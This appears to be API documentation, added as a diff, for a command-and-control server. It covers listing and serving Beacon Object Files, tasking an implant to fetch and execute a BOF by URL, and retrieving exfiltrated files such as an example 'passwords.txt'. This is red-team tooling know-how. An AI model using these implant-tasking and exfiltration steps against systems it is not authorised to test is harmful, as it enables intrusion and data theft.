@@ -1,0 +1,134 @@
+---
+title: "BOFs API: browse and fetch BOF files"
+description: "List and retrieve Beacon Object Files stored in the BOFs/ directory on the carved server via GET /api/bofs and GET /api/bofs/{filename}."
+---
+
+The BOFs API provides access to Beacon Object Files (`.o` files) stored in the `BOFs/` directory on the server. Use it to browse available BOFs and retrieve their binary content for execution via the `bof` task type. The server restricts access to `.o` files only and prevents path traversal by checking that the requested filename has no directory components.
+
+## GET /api/bofs
+
+List all `.o` files present in the `BOFs/` directory. Subdirectories and files with other extensions are excluded. Returns an empty array if the directory does not exist.
+
+**Response**
+
+An array of BOF file entries.
+
+<ResponseField name="name" type="string">
+  Filename of the BOF (e.g. `whoami.o`).
+</ResponseField>
+
+<ResponseField name="size" type="integer">
+  File size in bytes.
+</ResponseField>
+
+```bash
+curl -b cookies.txt http://localhost:9000/api/bofs
+```
+
+**Example response**
+
+```json
+{
+  "success": true,
+  "data": [
+    { "name": "whoami.o", "size": 14336 },
+    { "name": "portscan.o", "size": 28672 }
+  ]
+}
+```
+
+## GET /api/bofs/{filename}
+
+Retrieve the binary content of a BOF file, base64-encoded. Only `.o` files are served. Requests for files with path separators or non-`.o` extensions are rejected with `400 Bad Request`.
+
+<ParamField path="filename" type="string" required>
+  Filename of the BOF to retrieve (e.g. `whoami.o`). Must be a bare filename with no directory components.
+</ParamField>
+
+**Response**
+
+<ResponseField name="name" type="string">
+  Filename of the BOF.
+</ResponseField>
+
+<ResponseField name="data" type="string">
+  Base64-encoded binary content of the `.o` file.
+</ResponseField>
+
+<ResponseField name="size" type="integer">
+  Size of the file in bytes.
+</ResponseField>
+
+**Error responses**
+
+| Status | Condition |
+|---|---|
+| `400 Bad Request` | Filename contains path separators or does not end in `.o` |
+| `404 Not Found` | File does not exist in the `BOFs/` directory |
+
+```bash
+curl -b cookies.txt http://localhost:9000/api/bofs/whoami.o
+```
+
+### Passing a BOF URL to the bof task
+
+When creating a `bof` task, pass the full server URL to the BOF in the `args` field as a JSON-encoded object with a `url` key. The implant fetches the file from the server at execution time.
+
+```bash
+curl -b cookies.txt -X POST http://localhost:9000/api/implants/<implant-id>/tasks \
+  -H "Content-Type: application/json" \
+  -d '{"type": "bof", "args": ["{\"url\":\"http://localhost:9000/api/bofs/whoami.o\"}"]}'
+```
+
+<Tip>
+  Replace `localhost` with the server's public IP or hostname when the implant is on a remote host.
+</Tip>
+
+## GET /api/exfil
+
+List all files that have been exfiltrated to the server via the `exfil` task. Files are stored under `uploads/exfil/` on the server. Returns an empty array if the directory does not exist.
+
+**Response**
+
+An array of exfil file entries.
+
+<ResponseField name="name" type="string">
+  Filename as stored on the server.
+</ResponseField>
+
+<ResponseField name="size" type="integer">
+  File size in bytes.
+</ResponseField>
+
+<ResponseField name="created" type="string">
+  RFC 3339 timestamp based on the file's modification time.
+</ResponseField>
+
+```bash
+curl -b cookies.txt http://localhost:9000/api/exfil
+```
+
+## GET /api/exfil/{filename}
+
+Download an exfiltrated file. The server uses `http.ServeFile` to serve the file, so standard HTTP range requests are supported. Path traversal is prevented by the same `filepath.Base` check used by the BOF endpoint.
+
+<ParamField path="filename" type="string" required>
+  Filename to download. Must be a bare filename with no directory components.
+</ParamField>
+
+**Error responses**
+
+| Status | Condition |
+|---|---|
+| `400 Bad Request` | Filename contains path separators |
+| `404 Not Found` | File does not exist in `uploads/exfil/` |
+
+```bash
+curl -b cookies.txt \
+  http://localhost:9000/api/exfil/passwords.txt \
+  --output passwords.txt
+```
+
+<Warning>
+  Exfiltrated files are stored on disk in plaintext. Secure the server's filesystem accordingly.
+</Warning>
